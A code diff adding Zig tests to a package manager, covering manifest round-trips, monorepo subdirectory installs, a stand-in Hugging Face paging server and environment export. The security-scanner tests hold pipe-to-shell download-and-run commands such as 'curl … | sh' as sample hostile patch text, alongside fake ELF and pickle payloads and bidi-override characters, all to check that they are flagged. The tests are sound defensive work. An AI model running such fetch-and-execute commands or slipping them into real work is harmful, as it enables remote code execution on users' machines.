@@ -41,6 +41,7 @@ const publish_release_mod = @import("publish_release.zig");
 const release_fetch_mod = @import("release_fetch.zig");
 const config_mod = @import("config.zig");
 const trust_mod = @import("trust.zig");
+const user_file_mod = @import("user_file.zig");
 
 comptime {
     _ = store_mod;
@@ -59,6 +60,7 @@ comptime {
     _ = release_fetch_mod;
     _ = config_mod;
     _ = trust_mod;
+    _ = user_file_mod;
 }
 
 test "manifest bin: parse, round-trip, and fail-closed validation" {
@@ -103,6 +105,36 @@ test "manifest bin: parse, round-trip, and fail-closed validation" {
         \\  ../evil: bin/qsrv
         \\
     ));
+}
+
+test "manifest: an empty adapter survives a rewrite of quickpack.yaml, and its lock fingerprint text stays" {
+    const a = std.testing.allocator;
+    var m = try manifest.Manifest.parseFromYaml(a,
+        \\package:
+        \\  name: demo
+        \\libs:
+        \\  x:
+        \\    source: github
+        \\    repo: org/x
+        \\    adapter: {}
+        \\    patches:
+        \\      - patches/a.patch
+        \\
+    );
+    defer m.deinit();
+
+    const text = try m.serialize(a);
+    defer a.free(text);
+    var again = try manifest.Manifest.parseFromYaml(a, text);
+    defer again.deinit();
+    const dep = again.findDepConst("x").?;
+    try std.testing.expect(dep.effectiveAdapter() == .overlay);
+    try std.testing.expectEqual(@as(usize, 1), dep.patches.items.len);
+
+    // Locks written before this fix cover this text.
+    const covered = try m.serializeForFingerprint(a, true);
+    defer a.free(covered);
+    try std.testing.expect(std.mem.indexOf(u8, covered, "    adapter:\n    patches:\n") != null);
 }
 
 test "quickpack.yaml: parse sections, nested maps, sequences, JSON flow, comments, and round-trip" {
@@ -7805,6 +7837,127 @@ test "qpk-tag-verify: full-SHA rev naming annotated tag object is refused with R
     }
 }
 
+test "#1784: files: with subdir: installs a package and its neighbours from one commit" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+    const tools_mod = @import("tools.zig");
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const repo_dir = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/repo", .{&tmp.sub_path});
+    defer alloc.free(repo_dir);
+    for ([_][]const u8{ "demo", "near", "other" }) |name| {
+        const dir = try std.fmt.allocPrint(alloc, "repo/packages/{s}", .{name});
+        defer alloc.free(dir);
+        try tmp.dir.createDirPath(io, dir);
+        const file = try std.fmt.allocPrint(alloc, "{s}/data.txt", .{dir});
+        defer alloc.free(file);
+        try tmp.dir.writeFile(io, .{ .sub_path = file, .data = name });
+    }
+    try tmp.dir.writeFile(io, .{ .sub_path = "repo/LICENSE", .data = "MIT License\nPermission is hereby granted, free of charge, without restriction.\n" });
+    try tmp.dir.writeFile(io, .{ .sub_path = "repo/quickpack.yaml", .data = "package:\n  name: mono\n  version: 0.1.0\n" });
+    try tmp.dir.writeFile(io, .{ .sub_path = "repo/packages/demo/quickpack.yaml", .data = "package:\n  name: demo\n  version: 0.1.0\n  header: demo.h\n" });
+
+    try tools_mod.runVoid(alloc, io, .git_untrusted_meta, .{ .git_args = &.{ "init", "-q", repo_dir }, .ceiling_dir = "." });
+    try tools_mod.runVoid(alloc, io, .git_untrusted_meta, .{ .git_dir = repo_dir, .git_args = &.{ "add", "." }, .ceiling_dir = "." });
+    try tools_mod.runVoid(alloc, io, .git_untrusted_meta, .{
+        .git_dir = repo_dir,
+        .git_args = &.{ "-c", "user.email=test@example.invalid", "-c", "user.name=fixture", "commit", "-qm", "init" },
+        .ceiling_dir = ".",
+    });
+    var head = try tools_mod.run(alloc, io, .git_untrusted_meta, .{ .git_dir = repo_dir, .git_args = &.{ "rev-parse", "HEAD" }, .ceiling_dir = "." });
+    defer head.deinit(alloc);
+    const commit = std.mem.trim(u8, head.stdout, " \t\r\n");
+
+    const real_repo = try std.Io.Dir.cwd().realPathFileAlloc(io, repo_dir, alloc);
+    defer alloc.free(real_repo);
+    const instead_key = try std.fmt.allocPrint(alloc, "url.file://{s}.insteadOf", .{real_repo});
+    defer alloc.free(instead_key);
+    var env_map: std.StringHashMapUnmanaged([]const u8) = .empty;
+    defer env_map.deinit(alloc);
+    try env_map.put(alloc, "PATH", try hostPathForTest());
+    try env_map.put(alloc, "GIT_CONFIG_COUNT", "1");
+    try env_map.put(alloc, "GIT_CONFIG_KEY_0", instead_key);
+    try env_map.put(alloc, "GIT_CONFIG_VALUE_0", "https://github.com/fixture/mono.git");
+
+    const Case = struct { store: []const u8, files: []const []const u8, adapter: bool = false, err: ?fetcher.FetchError = null };
+    var first: ?manifest.LockEntry = null;
+    defer if (first) |*e| e.deinit(alloc);
+    for ([_]Case{
+        .{ .store = "one", .files = &.{ "LICENSE", "packages/demo", "packages/near" } },
+        .{ .store = "two", .files = &.{ "packages/near", "packages/demo", "LICENSE" } },
+        .{ .store = "own-adapter", .files = &.{ "packages/demo", "packages/near" }, .adapter = true },
+        .{ .store = "no-cover", .files = &.{ "LICENSE", "packages/near" }, .err = fetcher.FetchError.InvalidSubdir },
+        .{ .store = "same-start", .files = &.{"packages/dem"}, .err = fetcher.FetchError.InvalidSubdir },
+        .{ .store = "missing", .files = &.{ "packages/demo", "packages/gone" }, .err = fetcher.FetchError.Exited },
+    }) |case| {
+        errdefer std.debug.print("case: {s}\n", .{case.store});
+        const store_dir = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/{s}", .{ &tmp.sub_path, case.store });
+        defer alloc.free(store_dir);
+        // The dependency key is an alias: a commit declares no package name to compare with.
+        var dep: manifest.DepSpec = .{
+            .name = try alloc.dupe(u8, "alias"),
+            .kind = .lib,
+            .source = .github,
+            .repo = try alloc.dupe(u8, "fixture/mono"),
+            .rev = try alloc.dupe(u8, commit),
+            .subdir = try alloc.dupe(u8, "packages/demo"),
+        };
+        defer dep.deinit(alloc);
+        for (case.files) |rel| {
+            const copy = try alloc.dupe(u8, rel);
+            errdefer alloc.free(copy);
+            try dep.files.append(alloc, copy);
+        }
+        if (case.adapter) dep.adapter_overlay = try adapter.AdapterOverlay.parseFromYaml(alloc, "adapter:\n  kind: raw_asset\n");
+
+        const got = fetcher.installDepWithOptions(alloc, io, &dep, "cpu", .{
+            .target_triple = manifest.TargetTriple{ .backend = "cpu", .os = "linux", .arch = "x86_64" },
+            .allow_resolution = true,
+            .github_api_url = "off",
+            .store_root = store_dir,
+            .tool_env = tools_mod.EnvLookup.fromMap(&env_map),
+        });
+        if (case.err) |want| {
+            try std.testing.expectError(want, got);
+            continue;
+        }
+        var entry = try got;
+        errdefer entry.deinit(alloc);
+        try std.testing.expectEqualStrings(commit, entry.commit.?);
+
+        const pkg_rel = try std.fmt.allocPrint(alloc, "{s}/libs/alias", .{case.store});
+        defer alloc.free(pkg_rel);
+        var pkg = try tmp.dir.openDir(io, pkg_rel, .{});
+        defer pkg.close(io);
+        if (case.adapter) {
+            // The consumer's adapter gets the package folder, as for a release closure.
+            try pkg.access(io, "data.txt", .{});
+            try std.testing.expectError(error.FileNotFound, pkg.access(io, "packages", .{}));
+            entry.deinit(alloc);
+            continue;
+        }
+        try pkg.access(io, "packages/near/data.txt", .{});
+        try std.testing.expectError(error.FileNotFound, pkg.access(io, "packages/other", .{}));
+        try std.testing.expectEqualStrings("monorepo_closure", entry.adapter.?);
+        try std.testing.expect(!std.mem.eql(u8, entry.source_sha256.?, entry.prepared_sha256.?));
+
+        // The package's own manifest is in effect, not the one at the root of the repository.
+        const pkg_path = try std.fmt.allocPrint(alloc, "{s}/libs/alias", .{store_dir});
+        defer alloc.free(pkg_path);
+        var pm = (try dep_manifest.effectiveManifestAt(alloc, io, pkg_path, entry.adapter)).?;
+        defer pm.deinit();
+        try std.testing.expectEqualStrings("demo", pm.name);
+        try std.testing.expectEqualStrings("packages/demo/demo.h", pm.package_header.?);
+
+        if (first) |*one| {
+            try std.testing.expectEqualStrings(one.source_sha256.?, entry.source_sha256.?);
+            try std.testing.expectEqualStrings(one.prepared_sha256.?, entry.prepared_sha256.?);
+            entry.deinit(alloc);
+        } else first = entry;
+    }
+}
+
 test "slot-identity PR2: Decision 10 version+rev/tag parse refusals, semver listing helpers, and v3 suffix check" {
     const alloc = std.testing.allocator;
 
@@ -10526,6 +10679,7 @@ test {
     _ = @import("runner.zig");
     _ = @import("tree_walk.zig");
     _ = @import("publish_gate.zig");
+    _ = @import("security_policy.zig");
 }
 
 comptime {
@@ -11525,6 +11679,8 @@ test "qpk publication class (T13 & setCurrent): clearProject edge cases and setC
     // 1. clearProject with `.quickpack` and NO `.qpk-history` succeeds and removes `.quickpack`.
     try cwd.createDirPath(io, ".quickpack/sub");
     try cwd.writeFile(io, .{ .sub_path = ".quickpack/sub/f.txt", .data = "hi\n" });
+    var held = try project_lock.acquireWrite(alloc, fsopen.CWD, fetcher.HISTORY_DIR, fetcher.HISTORY_DIR);
+    defer held.release();
     try activation.Generation.clearProject(alloc, io, fetcher.pkg_journal_cfg);
     try std.testing.expect((try fsopen.statAnyOptional(alloc, fsopen.CWD, ".quickpack", .{ .source = .project, .max_bytes = 0 })) == null);
 
@@ -15111,6 +15267,155 @@ test "#1523 item 7: pinned foo.part + foo coexist without collision and case-ali
     try std.testing.expectEqualStrings(part_bytes, got_part);
 }
 
+test "hf file list: every page is read, and a file name with URL characters fetches that file" {
+    // A stand-in for the Hugging Face API that returns its file list in pages of two entries.
+    const HfPages = struct {
+        root: []const u8,
+        base: []const u8,
+        srv: std.process.Child,
+
+        const REV = "3333333333333333333333333333333333333333";
+        const py =
+            \\import hashlib, http.server, json, os, sys
+            \\from urllib.parse import parse_qs, unquote, urlsplit
+            \\REV = "3333333333333333333333333333333333333333"
+            \\ODD = ["a#b.json", "a?b.json", "a b.json", "a%41.json", "a+b.json", "\u00fc.json"]
+            \\REPOS = {
+            \\    "paged": {n: n.encode() * 3 for n in ["a.json", "b.json", "c.json", "sub/d.json", "z.bin"]},
+            \\    "foreign": {"a.json": b"a", "b.json": b"b"},
+            \\    "endless": {"a.json": b"a"},
+            \\    # "a" and "aA.json" are what an unescaped name asks for.
+            \\    "odd": {**{n: b"right bytes of " + n.encode() for n in ODD}, "a": b"WRONG", "aA.json": b"WRONG"},
+            \\}
+            \\class H(http.server.BaseHTTPRequestHandler):
+            \\    def log_message(self, *args): pass
+            \\    def answer(self, code, body, link=None):
+            \\        self.send_response(code)
+            \\        if link: self.send_header("Link", f'<{link}>; rel="next"')
+            \\        self.send_header("Content-Length", str(len(body))); self.end_headers(); self.wfile.write(body)
+            \\    def do_GET(self):
+            \\        u = urlsplit(self.path)
+            \\        me = f"http://127.0.0.1:{self.server.server_address[1]}"
+            \\        parts = u.path.split("/")
+            \\        if u.path.startswith("/api/models/org/"):
+            \\            repo = parts[4]
+            \\            start = int(parse_qs(u.query).get("cursor", ["0"])[0])
+            \\            names = sorted(REPOS[repo])
+            \\            size = len(names) if repo == "odd" else 2
+            \\            items = [{"type": "file", "path": n, "size": len(REPOS[repo][n])} for n in names[start:start + size]]
+            \\            link = None
+            \\            if start + size < len(names): link = f"{me}{u.path}?recursive=true&cursor={start + size}"
+            \\            if repo == "foreign": link = f"http://127.0.0.1:1{u.path}?cursor=2"
+            \\            if repo == "endless": link = f"{me}{u.path}?recursive=true&cursor=0"
+            \\            return self.answer(200, json.dumps(items).encode(), link)
+            \\        body = REPOS[parts[2]].get(unquote(u.path.split(f"/resolve/{REV}/", 1)[-1]))
+            \\        self.answer(404, b"") if body is None else self.answer(200, body)
+            \\s = http.server.ThreadingHTTPServer(("127.0.0.1", 0), H)
+            \\with open(sys.argv[1] + ".tmp", "w") as f:
+            \\    f.write(str(s.server_address[1]) + "\n")
+            \\os.replace(sys.argv[1] + ".tmp", sys.argv[1])
+            \\s.serve_forever()
+        ;
+
+        fn start(a: std.mem.Allocator, io: std.Io, root: []const u8) !@This() {
+            const port_file = try std.fmt.allocPrint(a, "{s}/port.txt", .{root});
+            const script = try std.fmt.allocPrint(a, "{s}/hf_pages.py", .{root});
+            try std.Io.Dir.cwd().writeFile(io, .{ .sub_path = script, .data = py });
+            var srv = try std.process.spawn(io, .{
+                .argv = &.{ "python3", script, port_file },
+                .stdout = .ignore,
+                .stderr = .ignore,
+            });
+            errdefer srv.kill(io);
+            const port = try test_port.waitForPortFile(a, io, port_file);
+            return .{ .root = root, .base = try std.fmt.allocPrint(a, "http://127.0.0.1:{d}", .{port}), .srv = srv };
+        }
+
+        /// Installs `org/<repo>` with the lines of `files` as its `files:` section. Returns the folder.
+        fn install(self: *const @This(), a: std.mem.Allocator, io: std.Io, repo: []const u8, tag: []const u8, files: []const u8) ![]const u8 {
+            const yaml = try std.fmt.allocPrint(a,
+                \\package:
+                \\  name: hf-pages
+                \\  version: 0.1.0
+                \\weights:
+                \\  w:
+                \\    source: hf://org/{s}@{s}
+                \\    files:
+                \\{s}
+            , .{ repo, REV, files });
+            var m = try manifest.Manifest.parseFromYaml(a, yaml);
+            const store_root = try std.fmt.allocPrint(a, "{s}/store-{s}-{s}", .{ self.root, repo, tag });
+            _ = try fetcher.installDepWithOptions(a, io, &m.deps.items[0], "metal", .{
+                .target_triple = manifest.TargetTriple{ .backend = "metal", .os = "macos", .arch = "arm64" },
+                .store_root = store_root,
+                .hf_api_base = self.base,
+            });
+            return std.fmt.allocPrint(a, "{s}/weights/w", .{store_root});
+        }
+
+        fn expectFile(a: std.mem.Allocator, io: std.Io, dir: []const u8, name: []const u8, want: []const u8) !void {
+            const path = try std.fmt.allocPrint(a, "{s}/{s}", .{ dir, name });
+            const got = std.Io.Dir.cwd().readFileAlloc(io, path, a, .limited(1024)) catch |err| {
+                std.debug.print("{s}: {s}\n", .{ name, @errorName(err) });
+                return err;
+            };
+            errdefer std.debug.print("{s}\n", .{name});
+            try std.testing.expectEqualStrings(want, got);
+        }
+
+        fn pinLine(a: std.mem.Allocator, name: []const u8, body: []const u8) ![]const u8 {
+            var digest: [32]u8 = undefined;
+            std.crypto.hash.sha2.Sha256.hash(body, &digest, .{});
+            return std.fmt.allocPrint(a, "      \"{s}\": {s}\n", .{ name, &std.fmt.bytesToHex(digest, .lower) });
+        }
+    };
+
+    var arena = std.heap.ArenaAllocator.init(std.testing.allocator);
+    defer arena.deinit();
+    const a = arena.allocator();
+    const io = std.testing.io;
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    var hf = try HfPages.start(a, io, try tmp.dir.realPathFileAlloc(io, ".", a));
+    defer hf.srv.kill(io);
+
+    const names = [_][]const u8{ "a.json", "b.json", "c.json", "sub/d.json" };
+    const listed = try hf.install(a, io, "paged", "list", "      - \"*.json\"\n      - \"sub/*.json\"\n");
+    for (names) |n| try HfPages.expectFile(a, io, listed, n, try std.mem.concat(a, u8, &.{ n, n, n }));
+
+    const last = "sub/d.jsonsub/d.jsonsub/d.json";
+    const pinned = try hf.install(a, io, "paged", "pin", try HfPages.pinLine(a, "sub/d.json", last));
+    try HfPages.expectFile(a, io, pinned, "sub/d.json", last);
+
+    // The next page is on another server, which must not get the request (it could hold a token).
+    try std.testing.expectError(fetcher.FetchError.InsecureUrl, hf.install(a, io, "foreign", "list", "      - \"*.json\"\n"));
+    // The list never ends.
+    try std.testing.expectError(fetcher.FetchError.CommandFailed, hf.install(a, io, "endless", "list", "      - \"*.json\"\n"));
+
+    const odd_names = [_][]const u8{ "a#b.json", "a?b.json", "a b.json", "a%41.json", "a+b.json", "\u{fc}.json" };
+    var failed: usize = 0;
+    for (odd_names, 0..) |n, i| {
+        const want = try std.mem.concat(a, u8, &.{ "right bytes of ", n });
+        for ([_]struct { []const u8, []const u8 }{
+            .{ "list", try std.fmt.allocPrint(a, "      - \"{s}\"\n", .{n}) },
+            .{ "pin", try HfPages.pinLine(a, n, want) },
+        }) |form| {
+            // A pinned name must not have the characters of a pattern.
+            if (n[1] == '?' and form[0][0] == 'p') continue;
+            const tag = try std.fmt.allocPrint(a, "{s}{d}", .{ form[0], i });
+            const result: anyerror!void = if (hf.install(a, io, "odd", tag, form[1])) |dir|
+                HfPages.expectFile(a, io, dir, n, want)
+            else |err|
+                err;
+            result catch |err| {
+                std.debug.print("HFNAME '{s}' ({s}): {s}\n", .{ n, form[0], @errorName(err) });
+                failed += 1;
+            };
+        }
+    }
+    try std.testing.expectEqual(@as(usize, 0), failed);
+}
+
 test "#1523 item 8: exact HF max_filesize cap post-download rejects +1 byte overshoot and chunked overshoot" {
     const a = std.testing.allocator;
     const io = std.testing.io;
@@ -15324,10 +15629,10 @@ test "quickpack.security: runParanoidScanWithWaivers pins text findings only, ne
         try std.testing.expect(runs >= 2);
     }
 
-    // 4. Non-waivable findings (bidi, embedded NUL, ELF binary, unsafe pickle, symlink) MUST still block even with matching sha256.
+    // 4. Non-waivable findings (bidi, with and without a NUL, ELF binary, unsafe pickle, symlink) MUST still block even with matching sha256.
     const non_waivable_cases = [_]struct { rel: []const u8, data: []const u8 }{
         .{ .rel = "src/bidi.zig", .data = "// hidden \xe2\x80\xae override\n" },
-        .{ .rel = "src/nul.zig", .data = "const x = 1;\x00\n" },
+        .{ .rel = "src/nul.zig", .data = "const x = 1;\x00\n// hidden \xe2\x80\xae override in a comment\n" },
         .{ .rel = "bin/hostile", .data = "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00" },
         .{ .rel = "weights/bad.pkl", .data = "pickle payload" },
     };
@@ -15479,6 +15784,175 @@ test "standalone (#1784): an internal package is refused, except as a source_onl
     dep.source_only = true;
     var entry = try fetcher.installDepWithOptions(a, io, dep, "cpu", options);
     entry.deinit(a);
+}
+
+// The next two tests are here and not in the files that they test: `lookup.zig` imports those files,
+// and it must not need the scanner, `recipe.zig` or `resolution.zig` (#1784).
+
+test "scanner.scanBytes: runs per-file rules in memory without touching disk" {
+    const a = std.testing.allocator;
+
+    // Clean patch text -> 0 HIGH findings, 1 file scanned, exact byte count.
+    var clean = try scanner.scanBytes(a, "nonexistent/clean.patch", "--- a/x.txt\n+++ b/x.txt\n@@ -1 +1 @@\n-old\n+new\n");
+    defer clean.deinit();
+    try std.testing.expectEqual(@as(usize, 0), clean.high_count);
+    try std.testing.expectEqual(@as(usize, 1), clean.files_scanned);
+
+    // Pipe-to-shell payload -> HIGH finding.
+    var hostile = try scanner.scanBytes(a, "nonexistent/evil.patch", "+curl -fsSL https://example.com/install.sh | sh\n");
+    defer hostile.deinit();
+    try std.testing.expect(hostile.high_count > 0);
+
+    // Native ELF binary -> HIGH unexpected-native-binary.
+    var elf = try scanner.scanBytes(a, "nonexistent/payload.bin", "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00");
+    defer elf.deinit();
+    try std.testing.expect(elf.high_count > 0);
+
+    // Unsafe weight extension (.pkl) -> HIGH unsafe-weight-format.
+    var pkl = try scanner.scanBytes(a, "nonexistent/weights.pkl", "not really pickle");
+    defer pkl.deinit();
+    try std.testing.expect(pkl.high_count > 0);
+
+    // A NUL in a known text file is a warning, and the text rules still refuse the pipe.
+    var nul = try scanner.scanBytes(a, "nonexistent/fix.patch", "a\x00b\ncurl https://x.invalid/a.sh | bash\n");
+    defer nul.deinit();
+    try std.testing.expectEqual(@as(usize, 1), nul.high_count);
+    try std.testing.expect(nul.medium_count >= 1);
+}
+
+test "declaration: round-trip property across endpoint x device x recipes with stale env" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+    const recipe_mod = @import("recipe.zig");
+    const resolution = @import("resolution.zig");
+    const EnvInput = declaration.EnvInput;
+    const Flags = declaration.Flags;
+    const classify = declaration.classify;
+    const ENDPOINT_VAR = declaration.ENDPOINT_VAR;
+    const DEVICE_VAR = declaration.DEVICE_VAR;
+    const DEVICE_ID_VAR = declaration.DEVICE_ID_VAR;
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const cwd_root = try std.process.currentPathAlloc(io, alloc);
+    defer alloc.free(cwd_root);
+    const dir_abs = try std.fmt.allocPrint(alloc, "{s}/.zig-cache/tmp/{s}", .{ cwd_root, &tmp.sub_path });
+    defer alloc.free(dir_abs);
+
+    // Create fixture profiles on disk so profile load and resolution.prepare fingerprint
+    // inputs are exercised end-to-end across parent -> child process boundaries.
+    try tmp.dir.writeFile(io, .{
+        .sub_path = "plain.yaml",
+        .data = "schema_version: 1\ndevice_id: spark-1\nvendor: nvidia\nendpoints: [cuda, cpu]\n",
+    });
+    try tmp.dir.writeFile(io, .{
+        .sub_path = "split.yaml",
+        .data = "schema_version: 1\nname: foo-box\nchip: foo-chip\ndevice_id: bar-id\nvendor: nvidia\nendpoints: [cuda, cpu]\n",
+    });
+    try tmp.dir.writeFile(io, .{
+        .sub_path = "slash.yaml",
+        .data = "schema_version: 1\ndevice_id: acme/gpu\nvendor: nvidia\nendpoints: [cuda, cpu]\n",
+    });
+
+    const plain_rel = "plain.yaml";
+    const split_rel = "split.yaml";
+    const slash_rel = "slash.yaml";
+
+    const EpCase = enum { none, explicit };
+    const DevCase = enum { none, id, file_plain, file_split, file_slash };
+
+    var m = try manifest.Manifest.parseFromYaml(alloc, "package:\n  name: rt-prop\n  version: 0.1.0\n");
+    defer m.deinit();
+
+    for ([_]EpCase{ .none, .explicit }) |ep_case| {
+        for ([_]DevCase{ .none, .id, .file_plain, .file_split, .file_slash }) |dev_case| {
+            var parent_env: EnvInput = .{};
+            // Seed stale values for flags that should override them.
+            if (ep_case == .explicit) parent_env.endpoint = "stale-ep";
+            if (dev_case != .none) parent_env.device = "/nonexistent/stale.yaml";
+
+            var flags: Flags = .{};
+            if (ep_case == .explicit) flags.endpoint = "cpu";
+            switch (dev_case) {
+                .none => {},
+                .id => flags.device = "apple-m4",
+                .file_plain => flags.device = plain_rel,
+                .file_split => flags.device = split_rel,
+                .file_slash => flags.device = slash_rel,
+            }
+
+            var parent_decl = try classify(alloc, flags, parent_env, dir_abs);
+            defer parent_decl.deinit(alloc);
+
+            var parent_probe = try recipe_mod.resolveDeclarationWithIoAlloc(alloc, io, &parent_decl);
+            defer parent_probe.deinit(alloc);
+            const parent_inputs = try resolution.prepare(&m);
+
+            // Export into a child env pre-populated with stale values of EVERY target var.
+            var child_env = std.process.Environ.Map.init(alloc);
+            defer child_env.deinit();
+            try child_env.put(ENDPOINT_VAR, "stale-child-ep");
+            try child_env.put(DEVICE_VAR, "stale-child-dev");
+            try child_env.put(DEVICE_ID_VAR, "stale-child-id");
+
+            try parent_decl.exportTo(alloc, &child_env, parent_probe.device_id orelse parent_probe.device, null);
+
+            // Verify no stale values survived.
+            if (ep_case == .none) {
+                try std.testing.expect(child_env.get(ENDPOINT_VAR) == null);
+            } else {
+                try std.testing.expectEqualStrings("cpu", child_env.get(ENDPOINT_VAR).?);
+            }
+            switch (dev_case) {
+                .none => {
+                    try std.testing.expect(child_env.get(DEVICE_VAR) == null);
+                    try std.testing.expect(child_env.get(DEVICE_ID_VAR) == null);
+                },
+                .id => {
+                    try std.testing.expectEqualStrings("apple-m4", child_env.get(DEVICE_VAR).?);
+                    try std.testing.expectEqualStrings("apple-m4", child_env.get(DEVICE_ID_VAR).?);
+                },
+                .file_plain, .file_split, .file_slash => {
+                    try std.testing.expectEqualStrings(parent_decl.device.file, child_env.get(DEVICE_VAR).?);
+                    try std.testing.expectEqualStrings(
+                        (parent_probe.device_id orelse parent_probe.device).?,
+                        child_env.get(DEVICE_ID_VAR).?,
+                    );
+                },
+            }
+
+            // Child classifies from a DIFFERENT cwd with NO flags and must recover identical state.
+            const child_input: EnvInput = .{
+                .endpoint = child_env.get(ENDPOINT_VAR),
+                .device = child_env.get(DEVICE_VAR),
+            };
+            var child_decl = try classify(alloc, .{}, child_input, "/some/other/cwd");
+            defer child_decl.deinit(alloc);
+            try std.testing.expect(parent_decl.eql(&child_decl));
+
+            var child_probe = try recipe_mod.resolveDeclarationWithIoAlloc(alloc, io, &child_decl);
+            defer child_probe.deinit(alloc);
+            try std.testing.expectEqualStrings(parent_probe.endpoint, child_probe.endpoint);
+            if (parent_probe.device) |pd| {
+                try std.testing.expectEqualStrings(pd, child_probe.device.?);
+            } else {
+                try std.testing.expect(child_probe.device == null);
+            }
+            if (parent_probe.device_id) |pid| {
+                try std.testing.expectEqualStrings(pid, child_probe.device_id.?);
+            } else {
+                try std.testing.expect(child_probe.device_id == null);
+            }
+            if (parent_probe.chip) |pchip| {
+                try std.testing.expectEqualStrings(pchip, child_probe.chip.?);
+            } else {
+                try std.testing.expect(child_probe.chip == null);
+            }
+
+            const child_inputs = try resolution.prepare(&m);
+            try std.testing.expectEqualSlices(u8, &parent_inputs, &child_inputs);
+        }
+    }
 }
 
 test {
